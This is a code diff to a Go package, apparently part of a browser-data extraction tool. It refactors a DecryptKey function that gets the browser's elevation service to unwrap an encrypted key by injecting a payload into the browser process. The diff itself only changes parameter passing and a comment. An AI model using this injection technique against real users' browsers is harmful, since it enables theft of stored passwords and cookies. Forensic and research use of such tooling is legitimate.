@@ -3,7 +3,7 @@
 package abe
 
 import (
-	"encoding/base64"
+	"context"
 	"encoding/binary"
 	"fmt"
 
@@ -17,7 +17,7 @@ import (
 )
 
 // DecryptKey asks installation's elevation service to unwrap encryptedKey by injecting the payload into the browser.
-func DecryptKey(encryptedKey []byte, installation *Installation) ([]byte, error) {
+func DecryptKey(ctx context.Context, encryptedKey []byte, installation *Installation) ([]byte, error) {
 	packedElevator, err := packElevator(installation.Elevator)
 	if err != nil {
 		return nil, fmt.Errorf("abe: %w", err)
@@ -33,12 +33,12 @@ func DecryptKey(encryptedKey []byte, installation *Installation) ([]byte, error)
 		return nil, fmt.Errorf("abe: %w", err)
 	}
 
-	env := map[string]string{
-		bootstrap.EnvEncryptedKey: base64.StdEncoding.EncodeToString(encryptedKey),
-		bootstrap.EnvElevator:     base64.StdEncoding.EncodeToString(packedElevator),
-	}
-
-	key, err := injector.Inject(exePath, payloadBytes, env)
+	key, err := injector.Inject(ctx, injector.Request{
+		ExecutablePath: exePath,
+		Payload:        payloadBytes,
+		EncryptedKey:   encryptedKey,
+		Elevator:       packedElevator,
+	})
 	if err != nil {
 		return nil, fmt.Errorf("abe: inject into %s: %w", exePath, err)
 	}
@@ -46,7 +46,7 @@ func DecryptKey(encryptedKey []byte, installation *Installation) ([]byte, error)
 	return key, nil
 }
 
-// packElevator writes the HBD_ABE_IDS blob abe_extractor.c reads, at the offsets bootstrap_layout.h fixes.
+// packElevator writes the elevator blob abe_extractor.c reads, at the offsets bootstrap_layout.h fixes.
 func packElevator(elevator Elevator) ([]byte, error) {
 	clsid, err := windows.GUIDFromString(elevator.CLSID)
 	if err != nil {
